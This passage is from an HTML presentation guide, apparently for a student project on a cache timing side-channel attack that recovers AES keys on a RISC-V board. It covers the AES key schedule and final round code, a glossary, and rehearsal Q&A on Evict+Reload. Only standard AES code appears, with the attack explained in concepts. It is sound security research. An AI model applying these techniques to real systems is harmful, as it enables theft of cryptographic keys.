+positions just need the rotated column. That's why one table suffices to generate four.</li>
+</ul>
+<div class="note"><b>The S-box itself</b> is a standard 256-byte constant from the AES specification (it is the
+multiplicative inverse in GF(2⁸) followed by a fixed bit-mixing). We use the published values rather than
+recomputing them; that's completely standard.</div>
+<div class="say"><b>Say this:</b> "The four T-tables fold SubBytes, ShiftRows and MixColumns into lookups.
+I build <code>Te0</code> from the S-box: each entry is the substituted byte multiplied by the MixColumns
+coefficients 2, 1, 1, 3, where <code>xtime</code> does the multiply-by-2 in GF(2⁸). <code>Te1</code> to
+<code>Te3</code> are just rotations of <code>Te0</code>, because the matrix is circulant."</div>
+
+<h3>11.3 The key schedule — <code>aes_set_key</code></h3>
+<p>AES needs eleven 16-byte round keys (one before round 1, one per round) = 44 four-byte words. They are
+derived from the 16-byte key:</p>
+<pre><span class="k">static void</span> aes_set_key(<span class="k">const</span> uint8_t key[<span class="n">16</span>]){
+    <span class="k">for</span>(<span class="k">int</span> i=<span class="n">0</span>;i&lt;<span class="n">4</span>;i++) RK[i]=GETU32(key+<span class="n">4</span>*i);   <span class="c">// first 4 words = the key</span>
+    <span class="k">for</span>(<span class="k">int</span> i=<span class="n">4</span>;i&lt;<span class="n">44</span>;i++){
+        uint32_t t = RK[i-<span class="n">1</span>];                       <span class="c">// previous word</span>
+        <span class="k">if</span>(i%<span class="n">4</span>==<span class="n">0</span>){                             <span class="c">// every 4th word: transform it</span>
+            t = ROTR32(t,<span class="n">24</span>);                     <span class="c">// RotWord: rotate the 4 bytes</span>
+            t = ((uint32_t)sbox[(t&gt;&gt;<span class="n">24</span>)&amp;<span class="n">0xff</span>]&lt;&lt;<span class="n">24</span>)   <span class="c">// SubWord: S-box each byte</span>
+              ^ ((uint32_t)sbox[(t&gt;&gt;<span class="n">16</span>)&amp;<span class="n">0xff</span>]&lt;&lt;<span class="n">16</span>)
+              ^ ((uint32_t)sbox[(t&gt;&gt;<span class="n">8</span>)&amp;<span class="n">0xff</span>]&lt;&lt;<span class="n">8</span>)
+              ^ ((uint32_t)sbox[t&amp;<span class="n">0xff</span>]);
+            t ^= (uint32_t)Rcon[i/<span class="n">4</span>]&lt;&lt;<span class="n">24</span>;         <span class="c">// XOR the round constant</span>
+        }
+        RK[i] = RK[i-<span class="n">4</span>] ^ t;                     <span class="c">// each word depends on 4 words back</span>
+    }
+}</pre>
+<ul>
+<li><code>RK[0..3]</code> are just the original key bytes.</li>
+<li>Every later word is <code>RK[i] = RK[i-4] XOR t</code>, where <code>t</code> is the previous word —
+so each round key depends on the one before it.</li>
+<li>Every 4th word gets an extra twist: <b>RotWord</b> (rotate its bytes), <b>SubWord</b> (push each byte
+through the S-box), and <b>XOR <code>Rcon</code></b> (a round constant that differs each round, so the rounds
+aren't identical). <code>Rcon = {01,02,04,08,10,20,40,80,1b,36}</code> — successive powers of 2 in GF(2⁸).</li>
+<li><code>RK[40..43]</code> is the last round key, used in round 10.</li>
+</ul>
+<div class="say"><b>Say this:</b> "The key schedule expands the 16-byte key into eleven round keys. The first
+round key is the key itself; each following word is the word four positions back XORed with the previous word.
+Every fourth word is first rotated, substituted through the S-box, and XORed with a round constant — that
+non-linearity and the changing constant are what stop the round keys being trivially related."</div>
+
+<h3>11.4 The final round (round 10)</h3>
+<pre>t0 = ((uint32_t)sbox[s0&gt;&gt;<span class="n">24</span>]&lt;&lt;<span class="n">24</span>) ^ ((uint32_t)sbox[(s1&gt;&gt;<span class="n">16</span>)&amp;<span class="n">0xff</span>]&lt;&lt;<span class="n">16</span>)
+   ^ ((uint32_t)sbox[(s2&gt;&gt;<span class="n">8</span>)&amp;<span class="n">0xff</span>]&lt;&lt;<span class="n">8</span>) ^ sbox[s3&amp;<span class="n">0xff</span>] ^ RK[<span class="n">40</span>];</pre>
+<ul>
+<li>The last round does <b>SubBytes + ShiftRows + AddRoundKey but no MixColumns</b> (by AES's definition).</li>
+<li>So it reads the <b>S-box directly</b> instead of the <code>Te</code> tables — there's no column mixing to
+fold in. The byte picks (<code>s0&gt;&gt;24</code>, <code>(s1&gt;&gt;16)&amp;0xff</code>, …) encode the ShiftRows pattern.</li>
+<li>Finally XOR the last round key <code>RK[40..43]</code> → the ciphertext.</li>
+</ul>
+<div class="q"><b>If asked "why does the last round skip MixColumns?":</b> it's a design choice in the AES
+standard — a final MixColumns would add no security (it's invertible and public) but would cost performance,
+so the spec omits it. It also makes <b>last-round</b> attacks possible via the S-box tables, a known variant
+we could explore later.</div>
+
+<h3>11.5 Putting it together</h3>
+<p>So one encryption is: load plaintext, XOR the first round key (<code>RK[0..3]</code>); do 9 rounds of
+"four T-table reads + XOR round key"; then the final S-box round. The attack watches the table reads of the
+<b>very first</b> of those rounds, where the lookup index is still simply <code>plaintext ⊕ key</code>
+(Section 8).</p>
+</section>
+
+<!-- ============ 12 GLOSSARY ============ -->
+<section class="page-break" id="glossary">
+<h2>12. Glossary &amp; quick answers</h2>
+<table>
+<tr><th>Term</th><th>Plain meaning</th></tr>
+<tr><td>Cache line</td><td>the 64-byte block the cache moves in and out as one unit</td></tr>
+<tr><td>Set / way</td><td>the cache is a grid; an address maps to one <b>set</b> (a row), which has several
+<b>ways</b> (slots). Filling the ways evicts old lines.</td></tr>
+<tr><td>Hit / miss</td><td>data found in cache (fast) / not found (slow)</td></tr>
+<tr><td>Eviction</td><td>pushing a line out of the cache so the next access is a miss</td></tr>
+<tr><td>Eviction set</td><td>addresses that collide in one set, used to evict a target line cheaply</td></tr>
+<tr><td>Evict+Reload</td><td>evict a line, let the victim run, time a reload: fast = victim used it</td></tr>
+<tr><td>Covert channel</td><td>two cooperating programs signalling through cache timing</td></tr>
+<tr><td>Side channel</td><td>an innocent victim leaking a secret; attacker only observes</td></tr>
+<tr><td><code>rdcycle</code></td><td>RISC-V instruction reading the cycle counter (our stopwatch)</td></tr>
+<tr><td>T-tables</td><td>AES's precomputed lookup tables; the thing we watch</td></tr>
+<tr><td>S-box</td><td>AES's 256-byte substitution table (the non-linear step)</td></tr>
+<tr><td>Round key</td><td>the 16 bytes XORed into the state each round, derived from the key</td></tr>
+<tr><td>MixColumns</td><td>AES step that mixes the 4 bytes of each column (folded into the T-tables)</td></tr>
+<tr><td>GF(2⁸) / <code>xtime</code></td><td>AES's byte arithmetic; <code>xtime</code> = multiply by 2 in it</td></tr>
+</table>
+
+<h3>Rapid-fire Q&amp;A</h3>
+<ul>
+<li><b>Why RISC-V and not x86?</b> It's open hardware, and the attacks were only well-studied on x86/ARM; the
+project shows they carry over, after adapting around the missing flush instruction.</li>
+<li><b>Why can't you just use Flush+Reload?</b> No cache-flush instruction on this core (no Zicbom); I use
+eviction instead.</li>
+<li><b>Does Spectre work here?</b> No — the U54 is in-order with no speculation. This is strictly a cache attack.</li>
+<li><b>How accurate is the timer?</b> 1 cycle; a hit is exactly 5 cycles, a miss ~187.</li>
+<li><b>Did the key really stay secret?</b> Yes — in the two-process attack it lived only in the victim's
+memory; the attacker read it out through the cache, never from memory.</li>
+<li><b>What's next?</b> Stage 2: the same attack between <i>different cores</i>, which share only the L2 — needs
+an L2 eviction set built with physical addresses.</li>
+</ul>
+</section>
+
+<p class="small" style="color:#999; margin-top:24px; font-size:9pt;">Companion to the project report. All code
+excerpts are from the repository's <code>src/</code> directory; all measurements are from the physical
+BeagleV Fire board.</p>
+
+</div>
+</body>
+</html>
